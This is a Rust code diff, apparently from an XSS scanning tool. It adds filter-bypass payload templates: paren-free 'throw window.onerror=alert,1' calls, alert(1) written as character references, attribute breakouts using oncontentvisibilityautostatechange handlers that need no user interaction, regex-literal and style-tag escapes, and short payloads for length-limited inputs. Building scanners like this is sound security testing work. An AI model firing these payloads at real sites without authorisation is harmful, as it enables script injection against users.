@@ -36,6 +36,15 @@ const MAX_SYNTHESIZED: usize = 48;
 /// `confirm`/`print` alternates survive a denylist on the literal `alert`.
 const JS_FUNCS: &[&str] = &["alert(1)", "alert`1`", "confirm(1)"];
 
+/// A call for a filter that takes both parentheses and backticks, in script
+/// code: the thrown error reaches the handler the statement has just set.
+const JS_THROW: &str = "throw onerror=alert,1";
+
+/// `alert(1)` as character references: an attribute value is decoded before it
+/// runs, so this gets past a filter on parentheses, and past one that changes
+/// letters (`ALERT(1)` calls nothing).
+const REFERENCE_CALL: &str = "&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;";
+
 /// Leading-window ("positional") filter bypass — see [`positional_pad_payloads`].
 ///
 /// Digit run prepended to a tag payload so the real vector lands past a filter
@@ -116,6 +125,11 @@ impl<'a> FilterProfile<'a> {
         !self.invalid.contains(&c)
     }
 
+    /// Whether the filter takes every way to write a call.
+    fn no_call(&self) -> bool {
+        JS_FUNCS.iter().all(|call| !self.allows_str(call))
+    }
+
     /// True when every character of `s` is usable.
     fn allows_str(&self, s: &str) -> bool {
         s.chars().all(|c| self.allows(c))
@@ -170,7 +184,12 @@ const HTML_COMMENT_TEMPLATES: &[&str] = &[
 /// Single-quoted attribute value. The "stay-in-tag" event-injection shapes need
 /// no `<`/`>`, so they survive angle-stripping filters; the breakout shapes
 /// follow for the common case where angles are allowed.
+///
+/// The first shape needs no user and no visible element: it runs on
+/// `<input type=hidden>` and `<meta content>` too, where nothing can be hovered
+/// or focused.
 const ATTR_SQ_TEMPLATES: &[&str] = &[
+    "' style=content-visibility:auto oncontentvisibilityautostatechange={JS} class={CLASS} x='",
     "' onmouseover={JS} class={CLASS} x='",
     "' autofocus onfocus={JS} class={CLASS} x='",
     "' ontoggle={JS} popover class={CLASS} x='",
@@ -179,16 +198,17 @@ const ATTR_SQ_TEMPLATES: &[&str] = &[
     // Paren-free / backtick-free handler, for a filter that strips `(` `)` and
     // backticks — which neutralises every `{JS}` primitive above (`alert(1)`,
     // `` alert`1` ``, `confirm(1)`), so those templates are all char-gated out
-    // and this is the only surviving executor. `throw onerror=alert,1` sets
-    // `window.onerror = alert` then throws, invoking it with the error;
-    // `onerror=alert;throw 1` is the `;`-based mirror for a filter that also
-    // strips `,`. Each handler value is quoted (double-quote inside this
+    // and this is the only surviving executor. `throw window.onerror=alert,1`
+    // sets the page's error handler then throws, invoking it with the error (a
+    // bare `onerror` would set the element's own handler, which never sees it);
+    // `window.onerror=alert;throw 1` is the `;`-based mirror for a filter that
+    // also strips `,`. Each handler value is quoted (double-quote inside this
     // single-quote breakout) so its inner spaces stay in one attribute, and
     // carries an `id` marker (dup-`class` safe). Verifiable: the value carries
     // the literal `alert` sink token. Not gated on a filter result — when parens
     // survive, the `{JS}` forms above verify first and these are never reached.
-    "' onmouseover=\"throw onerror=alert,1\" id={ID} x='",
-    "' onmouseover=\"onerror=alert;throw 1\" id={ID} x='",
+    "' onmouseover=\"throw window.onerror=alert,1\" id={ID} x='",
+    "' onmouseover=\"window.onerror=alert;throw 1\" id={ID} x='",
     // Slash-separated mirrors of the stay-in-tag shapes above, for a server that
     // strips literal spaces from the reflection (which collapses the space-
     // separated shapes into one merged attribute). These are always emitted, not
@@ -215,6 +235,7 @@ const ATTR_SQ_TEMPLATES: &[&str] = &[
 
 /// Double-quoted attribute value (mirror of [`ATTR_SQ_TEMPLATES`]).
 const ATTR_DQ_TEMPLATES: &[&str] = &[
+    "\" style=content-visibility:auto oncontentvisibilityautostatechange={JS} class={CLASS} x=\"",
     "\" onmouseover={JS} class={CLASS} x=\"",
     "\" autofocus onfocus={JS} class={CLASS} x=\"",
     "\" ontoggle={JS} popover class={CLASS} x=\"",
@@ -223,8 +244,8 @@ const ATTR_DQ_TEMPLATES: &[&str] = &[
     // Paren-free / backtick-free handler (inner values single-quoted to nest in
     // the double-quote breakout); see the `ATTR_SQ_TEMPLATES` note. The only
     // executor left when a filter strips `(` `)` and backticks.
-    "\" onmouseover='throw onerror=alert,1' id={ID} x=\"",
-    "\" onmouseover='onerror=alert;throw 1' id={ID} x=\"",
+    "\" onmouseover='throw window.onerror=alert,1' id={ID} x=\"",
+    "\" onmouseover='window.onerror=alert;throw 1' id={ID} x=\"",
     // Slash-separated mirrors — survive space-stripping filters; see the
     // `ATTR_SQ_TEMPLATES` note for the quoting and `id`-marker reasoning (inner
     // values single-quoted here so they nest inside the double-quote breakout).
@@ -239,6 +260,7 @@ const ATTR_DQ_TEMPLATES: &[&str] = &[
 /// Unquoted attribute value: a space starts a new attribute on the same tag, or
 /// `>` closes the tag and a fresh tag follows.
 const ATTR_UNQUOTED_TEMPLATES: &[&str] = &[
+    "x style=content-visibility:auto oncontentvisibilityautostatechange={JS} class={CLASS} ",
     "x onmouseover={JS} class={CLASS} ",
     "x autofocus onfocus={JS} class={CLASS} ",
     "x ontoggle={JS} popover class={CLASS} ",
@@ -308,37 +330,51 @@ const JS_COMMENT_TEMPLATES: &[&str] = &[
 
 /// Raw JavaScript context (e.g. `var x = INJECT;`): no string to break out of.
 ///
-/// The two `/`-led templates close an enclosing **regex literal** (`var re =
-/// /^INJECT$/`) before running the payload: `compute_js_breakout` deliberately
-/// treats `/` only as division/comment (never a regex delimiter), so it never
-/// emits these — but a reflection inside a regex literal is a real, if uncommon,
-/// JS sink. `/;{JS}//` → `…/^/;alert(1)//$/…` (regex `/^/`, then the statement).
+/// The `x/`-led templates close an enclosing **regex literal** before running
+/// the payload: `compute_js_breakout` deliberately treats `/` only as
+/// division/comment (never a regex delimiter), so it never emits these — but a
+/// search page that highlights its term (`t.match(/INJECT/gi)`) is a real sink.
+/// The `x` matters: at the start of the literal a bare `/` would make `//`, a
+/// comment. [`JS_REGEX_TEMPLATE`] stays an expression, so it also works as a
+/// call argument.
 const JS_RAW_TEMPLATES: &[&str] = &[
     "{JS}",
     ";{JS};",
     ";{JS}//",
-    "/;{JS}//",
-    "/;{JS};/",
+    JS_REGEX_TEMPLATE,
+    "x/;{JS}//",
+    "\n{JS}\n",
     "</scRipt><svg onload={JS} class={CLASS}>",
 ];
+
+/// For a filter that knows the names of the dialogs. Nothing but the few
+/// templates here is ever tried in a stylesheet. Spells out [`REFERENCE_CALL`].
+const CSS_REFERENCE_TEMPLATE: &str =
+    "</stYle><svg onload=&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41; class={CLASS}>";
+
+/// Closes a regex literal, runs the payload, and opens another one.
+const JS_REGEX_TEMPLATE: &str = "x/-{JS}-/x";
 
 /// CSS context with no string delimiter (`<style>…INJECT…</style>`).
 const CSS_PLAIN_TEMPLATES: &[&str] = &[
     "</stYle><svg onload={JS} class={CLASS}>",
     "</stYle><img src=x onerror={JS} class={CLASS}>",
     "}</stYle><svg onload={JS} class={CLASS}>",
+    CSS_REFERENCE_TEMPLATE,
 ];
 
 /// CSS context inside a single-quoted value.
 const CSS_SQ_TEMPLATES: &[&str] = &[
     "');}</stYle><svg onload={JS} class={CLASS}>",
     "</stYle><svg onload={JS} class={CLASS}>",
+    CSS_REFERENCE_TEMPLATE,
 ];
 
 /// CSS context inside a double-quoted value.
 const CSS_DQ_TEMPLATES: &[&str] = &[
     "\");}</stYle><svg onload={JS} class={CLASS}>",
     "</stYle><svg onload={JS} class={CLASS}>",
+    CSS_REFERENCE_TEMPLATE,
 ];
 
 /// Pick the candidate template set for `context`, ordered by descending
@@ -388,6 +424,9 @@ fn templates_for(context: &InjectionContext) -> Vec<&'static str> {
                 )
             ) {
                 t.push("{JS}");
+                // Same for a regex literal followed by a string argument:
+                // `t.replace(/INJECT/g, '<b>$&</b>')`.
+                t.push(JS_REGEX_TEMPLATE);
             }
             t
         }
@@ -491,8 +530,17 @@ pub(crate) fn synthesize_payloads(
     let mut out: Vec<String> = Vec::new();
     let mut seen: std::collections::HashSet<String> = std::collections::HashSet::new();
 
+    let statement_only = matches!(context, InjectionContext::Javascript(_)) && profile.no_call();
+    let funcs: &[&str] = if statement_only {
+        &[JS_THROW]
+    } else {
+        JS_FUNCS
+    };
     'outer: for template in &templates {
-        for func in JS_FUNCS {
+        if statement_only && !takes_statement(template) {
+            continue;
+        }
+        for func in funcs {
             let payload = crate::scanning::markers::fill_markers(&template.replace("{JS}", func));
 
             // Filter-constraint guarantee: never emit a payload that uses a
@@ -511,6 +559,108 @@ pub(crate) fn synthesize_payloads(
     }
 
     out
+}
+
+/// Whether `{JS}` stands where a statement may start.
+fn takes_statement(template: &str) -> bool {
+    template
+        .find("{JS}")
+        .is_some_and(|at| at == 0 || matches!(template.as_bytes()[at - 1], b';' | b'\n' | b'/'))
+}
+
+/// Payloads for what the active probe found besides blocked characters. They go
+/// in front of everything else, because the ordinary shapes are known to fail:
+///
+/// - the server changes the case of letters (`case_folded`), or takes both
+///   parentheses and backticks: the call is written as [`REFERENCE_CALL`];
+/// - the value is cut or refused above some length (`length_limited`): the
+///   shortest working shapes, without a marker;
+/// - the quote around a string of script code is removed: a reference to it,
+///   which an `on*` handler decodes. (The context does not tell a handler from a
+///   `<script>`, where this is one request for nothing.)
+pub(crate) fn constrained_payloads(
+    context: &InjectionContext,
+    invalid_specials: &[char],
+    case_folded: bool,
+    length_limited: bool,
+) -> Vec<String> {
+    use InjectionContext as Ctx;
+    let profile = FilterProfile::new(invalid_specials);
+    let quote = match context {
+        Ctx::Attribute(delim) | Ctx::AttributeUrl(delim) => match delim {
+            Some(DelimiterType::SingleQuote) => "'",
+            Some(DelimiterType::DoubleQuote) => "\"",
+            _ => "",
+        },
+        _ => "",
+    };
+    let mut out: Vec<String> = Vec::new();
+    if case_folded || profile.no_call() {
+        // One payload for every element whose content is text to the parser: an
+        // end tag without its start tag is ignored.
+        const CLOSERS: &str = "</title></textarea></stYle></noscript></scRipt>";
+        let svg = format!("<svg onload={REFERENCE_CALL} class={{CLASS}}>");
+        match context {
+            Ctx::Html(Some(DelimiterType::Comment)) => out.push(format!("-->{svg}")),
+            Ctx::Html(_) => out.extend([svg.clone(), format!("{CLOSERS}{svg}")]),
+            Ctx::Css(_) => out.push(format!("</stYle>{svg}")),
+            // The last three are for an `on*` attribute.
+            Ctx::Javascript(_) => out.extend([
+                format!("</scRipt>{svg}"),
+                format!("\">{svg}"),
+                format!("'>{svg}"),
+                format!("\" onmouseover={REFERENCE_CALL} id={{ID}} x=\""),
+            ]),
+            Ctx::Attribute(_) | Ctx::AttributeUrl(_) => {
+                let (lead, tail) = if quote.is_empty() {
+                    ("x", String::new())
+                } else {
+                    (quote, format!("x={quote}"))
+                };
+                out.extend([
+                    format!(
+                        "{lead} style=content-visibility:auto oncontentvisibilityautostatechange={REFERENCE_CALL} class={{CLASS}} {tail}"
+                    ),
+                    format!("{lead} onmouseover={REFERENCE_CALL} id={{ID}} {tail}"),
+                    format!("{quote}>{svg}"),
+                ]);
+            }
+        }
+    }
+    if length_limited {
+        const SVG: &str = "<svg onload=alert(1)>";
+        match context {
+            Ctx::Html(Some(DelimiterType::Comment)) => out.push(format!("-->{SVG}")),
+            Ctx::Html(_) => {
+                out.extend(["", "</title>", "</textarea>"].map(|closer| format!("{closer}{SVG}")))
+            }
+            Ctx::Css(_) => out.push(format!("</stYle>{SVG}")),
+            Ctx::Javascript(_) => out.push(format!("</scRipt>{SVG}")),
+            Ctx::Attribute(_) | Ctx::AttributeUrl(_) => {
+                // The closing quote of the page ends the handler.
+                let handler = |name: &str| format!("x{quote} {name}={quote}alert(1)");
+                out.extend([
+                    format!("{quote}>{SVG}"),
+                    handler("onerror"),
+                    handler("onmouseover"),
+                ]);
+            }
+        }
+    }
+    if let Ctx::Javascript(Some(delim)) = context {
+        let quote = match delim {
+            DelimiterType::SingleQuote => Some(('\'', "&#39;")),
+            DelimiterType::DoubleQuote => Some(('"', "&#34;")),
+            _ => None,
+        };
+        if let Some((_, reference)) = quote.filter(|(q, _)| invalid_specials.contains(q)) {
+            out.push(format!("{reference}-alert(1)-{reference}"));
+        }
+    }
+    out.retain(|p| profile.allows_str(p));
+    out.iter()
+        .map(|p| crate::scanning::markers::fill_markers(p))
+        .collect()
 }
 
 /// Leading-window ("positional") filter bypass payloads.
